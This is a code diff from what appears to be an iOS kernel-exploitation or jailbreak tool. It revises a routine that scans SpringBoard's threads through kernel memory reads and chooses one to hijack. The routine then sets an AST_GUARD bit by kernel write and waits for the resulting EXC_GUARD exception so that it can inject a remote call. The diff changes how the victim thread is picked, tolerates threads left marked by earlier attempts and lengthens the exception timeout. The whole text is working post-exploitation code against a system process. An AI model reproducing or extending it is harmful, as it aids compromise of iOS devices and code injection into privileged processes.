@@ -10898,6 +10898,7 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay, BOOL runFiveIcon,
     uint64_t machInfoAddress = 0, codeAddress = 0, astWordAddress = 0;
     uint64_t guardCode = 0, machInfo = RCOSReasonGuard;
     uint64_t astBit = 0, astWord = 0;
+    BOOL astPreexisting = NO;
     BOOL actionsMayBeInstalled = NO;
     BOOL dummyMutexSafe = YES;
     BOOL guardPatched = NO, guardFieldsPatched = NO;
@@ -10975,32 +10976,46 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay, BOOL runFiveIcon,
             goto cleanup;
         }
         if (RCIsA15OrA16Target()) {
-            // The second list thread can be parked in an indefinite kernel
-            // wait, so an AST armed on it is never consumed and the
-            // first-exception wait times out. iOS 27 has no usable thread
-            // state word at thread+0x1f0 (stack_handoff clears
-            // machine.kstackptr on switch-out, and the old state slot reads
-            // garbage), so select by live CPU ownership instead: prefer the
-            // non-main thread that is active on a CPU
-            // (thread->machine.CpuDatap->active_thread == thread), then one
-            // that still holds a kernel stack pointer, then the second list
-            // thread. Every visited thread is logged for the DIAG echo.
+            // iOS 27 keeps no usable thread state word at thread+0x1f0, and
+            // machine.kstackptr / machine.CpuDatap are only populated while a
+            // thread owns a CPU (stack_handoff clears them on switch-out). A
+            // parked second list thread therefore keeps a pending AST forever:
+            // earlier builds armed AST_GUARD on thread idx=1 and the bit was
+            // still set when the next attempt ran. Match the iOS 27 reference
+            // selection over all task-owned threads instead: prefer a clean
+            // thread (no pending AST_GUARD, not in a Mach exception) that is
+            // active on a CPU, then one with a live kernel stack pointer, then
+            // the first clean task-owned thread (the main thread, which the
+            // run loop wakes regularly). Threads left carrying AST_GUARD by an
+            // earlier attempt on this boot are skipped as targets; only when
+            // every eligible thread is dirty does the first one get used (the
+            // guard snapshot below accepts a pre-set bit).
             uint64_t listHead = targetTask + o->task_threads;
             uint64_t cur = firstThread;
             uint64_t prev = listHead;
-            uint64_t nonMainActive = 0, nonMainActivePrev = 0;
-            uint64_t nonMainStack = 0, nonMainStackPrev = 0;
+            uint64_t cleanActive = 0, cleanActivePrev = 0;
+            uint64_t cleanStack = 0, cleanStackPrev = 0;
+            uint64_t cleanAny = 0, cleanAnyPrev = 0;
+            uint64_t dirtyAny = 0, dirtyAnyPrev = 0;
+            unsigned scanAstShift = (o->thread_ast & 7U) * 8U;
             for (unsigned index = 0; index < 64 && cur; ++index) {
                 uint64_t topts = 0, cpuRaw = 0, activeRaw = 0, kstackRaw = 0;
-                uint64_t cpu = 0, active = 0, kstack = 0;
+                uint64_t scanAstWord = 0, cpu = 0, active = 0, kstack = 0;
                 NSError *scanError = nil;
                 BOOL eligible = NO, activeOnCpu = NO, kstackLive = NO;
+                BOOL astGuard = NO, astRead = NO;
                 if (RCRead64(cur + o->thread_options, &topts, &scanError,
                              @"SpringBoard thread options")) {
-                    eligible = index != 0 &&
-                        (topts & RCThreadInMachException) == 0;
+                    eligible = (topts & RCThreadInMachException) == 0;
                 }
                 if (eligible) {
+                    astRead = RCRead64(cur + (o->thread_ast & ~7U),
+                                       &scanAstWord, &scanError,
+                                       @"SpringBoard thread AST qword");
+                    if (astRead) {
+                        astGuard = ((scanAstWord >> scanAstShift) &
+                                    (uint64_t)RCASTGuard) != 0;
+                    }
                     if (RCRead64(cur + o->thread_machine_cpu_data, &cpuRaw,
                                  &scanError,
                                  @"SpringBoard thread cpu_data")) {
@@ -11034,17 +11049,25 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay, BOOL runFiveIcon,
                     }
                 }
                 RCLog(logger,
-                      @"RC DUO TARGET_SCAN idx=%u thread=0x%016llx options=0x%016llx cpu=0x%016llx active=0x%016llx kstack=0x%016llx active_on_cpu=%d kstack_live=%d",
-                      index, cur, topts, cpu, active, kstack, activeOnCpu,
-                      kstackLive);
-                if (activeOnCpu && !nonMainActive) {
-                    nonMainActive = cur;
-                    nonMainActivePrev = prev;
-                    break;
-                }
-                if (kstackLive && !nonMainStack) {
-                    nonMainStack = cur;
-                    nonMainStackPrev = prev;
+                      @"RC DUO TARGET_SCAN idx=%u thread=0x%016llx options=0x%016llx ast_q=0x%016llx ast_guard=%d ast_read=%d cpu=0x%016llx active=0x%016llx kstack=0x%016llx active_on_cpu=%d kstack_live=%d",
+                      index, cur, topts, scanAstWord, astGuard, astRead,
+                      cpu, active, kstack, activeOnCpu, kstackLive);
+                if (eligible && astRead && !astGuard) {
+                    if (activeOnCpu && !cleanActive) {
+                        cleanActive = cur;
+                        cleanActivePrev = prev;
+                    }
+                    if (kstackLive && !cleanStack) {
+                        cleanStack = cur;
+                        cleanStackPrev = prev;
+                    }
+                    if (!cleanAny) {
+                        cleanAny = cur;
+                        cleanAnyPrev = prev;
+                    }
+                } else if (eligible && astRead && !dirtyAny) {
+                    dirtyAny = cur;
+                    dirtyAnyPrev = prev;
                 }
                 uint64_t next = 0;
                 if (!RCReadPointer(cur + o->thread_task_threads, &next,
@@ -11055,20 +11078,27 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay, BOOL runFiveIcon,
                 prev = cur;
                 cur = next;
             }
-            if (nonMainActive) {
-                targetThread = nonMainActive;
-                targetExpectedPrev = nonMainActivePrev;
-            } else if (nonMainStack) {
-                targetThread = nonMainStack;
-                targetExpectedPrev = nonMainStackPrev;
+            if (cleanActive) {
+                targetThread = cleanActive;
+                targetExpectedPrev = cleanActivePrev;
+            } else if (cleanStack) {
+                targetThread = cleanStack;
+                targetExpectedPrev = cleanStackPrev;
+            } else if (cleanAny) {
+                targetThread = cleanAny;
+                targetExpectedPrev = cleanAnyPrev;
+            } else if (dirtyAny) {
+                targetThread = dirtyAny;
+                targetExpectedPrev = dirtyAnyPrev;
             } else {
-                targetThread = secondThread;
-                targetExpectedPrev = firstThread;
+                targetThread = firstThread;
+                targetExpectedPrev = listHead;
             }
             RCLog(logger,
-                  @"RC DUO TARGET_PICK thread=0x%016llx prev=0x%016llx main=0x%016llx active_nonmain=%d kstack_nonmain=%d",
+                  @"RC DUO TARGET_PICK thread=0x%016llx prev=0x%016llx main=0x%016llx clean_active=%d clean_kstack=%d clean_any=%d dirty_fallback=%d",
                   targetThread, targetExpectedPrev, firstThread,
-                  nonMainActive != 0, nonMainStack != 0);
+                  cleanActive != 0, cleanStack != 0, cleanAny != 0,
+                  !cleanActive && !cleanStack && !cleanAny && dirtyAny != 0);
         } else {
             targetThread = secondThread;
             targetExpectedPrev = firstThread;
@@ -11178,10 +11208,16 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay, BOOL runFiveIcon,
     unsigned astShift = (o->thread_ast & 7U) * 8U;
     astBit = (uint64_t)RCASTGuard << astShift;
     astWord = originalASTWord | astBit;
-    if (originalASTWord & astBit) {
-        operationError = RCError(63,
-            @"target thread already carried AST_GUARD");
-        goto cleanup;
+    astPreexisting = (originalASTWord & astBit) != 0;
+    if (astPreexisting) {
+        // A thread left carrying AST_GUARD by an earlier attempt on this
+        // boot is still usable: the bit is already pending, the trigger
+        // max-store of the same word is an accepted no-op, and this attempt
+        // installs its own exception action on the thread before the worker
+        // issues the trigger. Only the selection preferred a clean thread.
+        RCLog(logger,
+              @"RC DUO GUARD ast_preexisting=1 thread=0x%016llx ast_word=0x%016llx continuing=1",
+              targetThread, originalASTWord);
     }
     if (machInfo <= originalMachInfo || guardCode <= originalCode) {
         operationError = RCError(67,
@@ -11376,7 +11412,10 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay, BOOL runFiveIcon,
     RCLog(logger, @"RC DUO INJECT ast=0x%x code=0x%016llx state=issued",
           RCASTGuard, guardCode);
 
-    if (!RCWaitException(exceptionPort, &firstException, 10000,
+    // The main thread may be asleep in its run loop when AST_GUARD is
+    // raised; it only consumes the AST on its next return to user mode. Give
+    // SpringBoard's run loop up to 45 seconds of wakeups to deliver it.
+    if (!RCWaitException(exceptionPort, &firstException, 45000,
                          &operationError, @"SpringBoard EXC_GUARD")) {
         goto cleanup;
     }
